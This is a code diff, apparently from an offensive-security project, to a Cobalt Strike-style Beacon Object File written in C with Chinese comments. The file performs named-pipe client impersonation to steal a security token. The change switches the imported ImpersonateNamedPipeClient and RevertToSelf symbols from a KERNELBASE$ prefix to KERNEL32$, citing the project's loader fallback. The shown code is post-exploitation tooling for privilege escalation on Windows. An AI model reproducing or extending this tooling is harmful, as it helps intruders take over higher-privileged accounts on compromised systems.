@@ -46,11 +46,11 @@ DECLSPEC_IMPORT BOOL  BeaconUseToken(HANDLE token);
 // ---- 动态解析的 Win32（BOF 惯例：DLL$Func，加载器用 LoadLibraryA + 哈希找符号）----
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateNamedPipeA(LPCSTR, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, LPSECURITY_ATTRIBUTES);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ConnectNamedPipe(HANDLE, LPOVERLAPPED);
-/* ImpersonateNamedPipeClient / RevertToSelf 在 kernel32 里是**转发导出**（-> kernelbase），
-   本项目 bof_loader 的 GetSymbolAddress 转发路径解析不出来（会报 BOF_ERROR_SYMBOL）。
-   直接引用 KERNELBASE 的非转发导出，走普通 `$ 解析即可。 */
-DECLSPEC_IMPORT BOOL   WINAPI KERNELBASE$ImpersonateNamedPipeClient(HANDLE);
-DECLSPEC_IMPORT BOOL   WINAPI KERNELBASE$RevertToSelf(void);
+/* 这两个在现代 Windows 的 kernel32 里没有按名导出（只在 kernelbase 里），
+   主仓库 bof_loader 已加跨模块兜底（kernelbase/kernel32/advapi32/ntdll），
+   所以这里照 CS BOF 的习惯写 KERNEL32$ 就行。 */
+DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ImpersonateNamedPipeClient(HANDLE);
+DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$RevertToSelf(void);
 
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateFileA(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$WriteFile(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
@@ -223,7 +223,7 @@ void go(char* args, int len)
         }
     }
 
-    if (!KERNELBASE$ImpersonateNamedPipeClient(g_pipe)) {
+    if (!KERNEL32$ImpersonateNamedPipeClient(g_pipe)) {
         BeaconPrintf(CALLBACK_ERROR, "ImpersonateNamedPipeClient failed (%lu)\n", KERNEL32$GetLastError());
         KERNEL32$CloseHandle(g_pipe);
         return;
@@ -262,7 +262,7 @@ void go(char* args, int len)
         BeaconPrintf(CALLBACK_ERROR, "OpenProcessToken failed (%lu)\n", KERNEL32$GetLastError());
     }
 
-    KERNELBASE$RevertToSelf();
+    KERNEL32$RevertToSelf();
     if (hImp)  KERNEL32$CloseHandle(hImp);
     if (hPrim) KERNEL32$CloseHandle(hPrim);
     KERNEL32$CloseHandle(g_pipe);
